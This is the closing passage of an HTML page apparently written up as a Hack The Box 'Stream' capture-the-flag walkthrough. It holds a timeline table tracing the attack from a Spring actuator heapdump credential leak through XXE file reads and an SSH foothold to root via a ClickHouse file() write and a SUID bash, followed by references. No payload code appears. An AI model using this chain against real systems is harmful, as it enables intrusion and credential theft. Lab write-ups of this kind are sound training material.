+<td><code>/actuator/heapdump</code> downloaded and grepped; <code>svc_events</code> ClickHouse credential recovered</td>
+</tr>
+<tr>
+<td>00:45</td>
+<td>Credential validated against ClickHouse; <code>partner_feed</code> schema and Kafka topics enumerated</td>
+</tr>
+<tr>
+<td>00:55</td>
+<td>Benign XXE marker confirms the ingest → Kafka → ClickHouse pipeline</td>
+</tr>
+<tr>
+<td>01:00</td>
+<td>XXE read of <code>/etc/passwd</code> confirms arbitrary file read</td>
+</tr>
+<tr>
+<td>01:10</td>
+<td>XXE read of Kafka <code>server.properties</code> leaks the <code>svc-infra</code> credential</td>
+</tr>
+<tr>
+<td>01:15</td>
+<td>SSH foothold established as <code>svc-infra</code></td>
+</tr>
+<tr>
+<td>01:30</td>
+<td><code>aidx-dlq-drainer</code> root service/timer and its source code discovered</td>
+</tr>
+<tr>
+<td>01:45</td>
+<td><code>/proc</code> sniffer + malformed XML trigger leaks the ClickHouse <code>default</code> password (CWE-214)</td>
+</tr>
+<tr>
+<td>02:00</td>
+<td><code>file()</code> write to the formatter path, DLQ re-triggered</td>
+</tr>
+<tr>
+<td>02:05</td>
+<td>Formatter executes as root; SUID <code>/bin/bash</code> obtained — root shell confirmed</td>
+</tr>
+</tbody>
+</table>
+<h2>References</h2>
+<ol>
+<li>OWASP. <em>XML External Entity (XXE) Prevention Cheat Sheet</em>. https://cheatsheetseries.owasp.org/cheatsheets/XML_External_Entity_Prevention_Cheat_Sheet.html</li>
+<li>OWASP. <em>OWASP Top 10 — A05:2021 Security Misconfiguration</em>. https://owasp.org/Top10/A05_2021-Security_Misconfiguration/</li>
+<li>Spring. <em>Spring Boot Actuator: Production-ready Features</em> (endpoint exposure &amp; security guidance). https://docs.spring.io/spring-boot/reference/actuator/</li>
+<li>ClickHouse. <em>file Table Function Documentation.</em> https://clickhouse.com/docs/en/sql-reference/table-functions/file</li>
+<li>CWE-611: Improper Restriction of XML External Entity Reference</li>
+<li>CWE-214: Invocation of Process Using Visible Sensitive Information</li>
+<li>CWE-732: Incorrect Permission Assignment for Critical Resource</li>
+<li>MITRE ATT&amp;CK: T1190 — Exploit Public-Facing Application; T1552 — Unsecured Credentials</li>
+</ol>
+
+        </article>
+    </main>
+
+    <!-- SIDEBAR KANAN UNTUK STRIP TOC -->
+    <aside class="toc-sidebar" aria-label="Table of Contents">
+        <div class="toc-wrapper">
+            <nav id="toc-nav" class="toc-nav">
+                <!-- JavaScript akan otomatis men-generate strip berdasarkan tag H2 -->
+            </nav>
+        </div>
+    </aside>
+</div>
+
+<section class="share-section" aria-labelledby="share-title">
+    <h2 id="share-title"><i class="fas fa-share-alt" aria-hidden="true"></i> Share This Write-up</h2>
+    <p>Found an interesting vulnerability or want to discuss it? Share this article with other security professionals:</p>
+    <div class="share-buttons">
+        <a href="https://twitter.com/intent/tweet?text=HTB%20Season%2012%3A%20Stream%20%E2%80%94%20Full%20Walkthrough&url=https%3A%2F%2Freyluchaabiell.github.io%2Fwriteups%2Fstream_writeup%2F" target="_blank" rel="noopener noreferrer" class="btn share-btn twitter"><i class="fab fa-x-twitter" aria-hidden="true"></i> X (Twitter)<span class="sr-only"> (opens in new tab)</span></a>
+        <a href="https://www.linkedin.com/sharing/share-offsite/?url=https%3A%2F%2Freyluchaabiell.github.io%2Fwriteups%2Fstream_writeup%2F" target="_blank" rel="noopener noreferrer" class="btn share-btn linkedin"><i class="fab fa-linkedin-in" aria-hidden="true"></i> LinkedIn<span class="sr-only"> (opens in new tab)</span></a>
+        <a href="https://api.whatsapp.com/send?text=HTB%20Season%2012%3A%20Stream%20%E2%80%94%20Full%20Walkthrough%20-%20https%3A%2F%2Freyluchaabiell.github.io%2Fwriteups%2Fstream_writeup%2F" target="_blank" rel="noopener noreferrer" class="btn share-btn whatsapp"><i class="fab fa-whatsapp" aria-hidden="true"></i> WhatsApp<span class="sr-only"> (opens in new tab)</span></a>
+        <button type="button" class="btn share-btn copy" data-copy>
+            <i class="fas fa-link" aria-hidden="true"></i> <span class="copy-label" data-done="Copied!" aria-live="polite">Copy Link</span>
+        </button>
+    </div>
+</section>
+
+
+<aside class="related-section" aria-labelledby="related-title">
+    <h2 id="related-title"><i class="fas fa-link" aria-hidden="true"></i> Related Content</h2>
+    <div class="card-grid">
+        
+        <article class="card">
+            <span class="category-badge">BOOT2ROOT</span>
+            <h3><a class="card-link" href="/writeups/touch_writeup/">HTB Season 12: Touch — Full Walkthrough</a></h3>
+        </article>
+        
+        <article class="card">
+            <span class="category-badge">BOOT2ROOT</span>
+            <h3><a class="card-link" href="/writeups/layover_writeup/">HTB Season 12: Layover — Full Walkthrough</a></h3>
+        </article>
+        
+    </div>
+</aside>
+
+
+            </div>
+        </main>
+
+        <footer class="main-footer">
+            <p class="disclaimer"><strong class="warn">Disclaimer:</strong> All information, techniques, and Proof of Concept (PoC) on this website are intended solely for educational and security research purposes. The author is not responsible for any misuse of this information.</p>
+            <p class="copyright">&copy; 2026 Reylucha Biel / Cybersecurity Journey. All rights reserved.</p>
+        </footer>
+    </div>
+</body>
+</html>
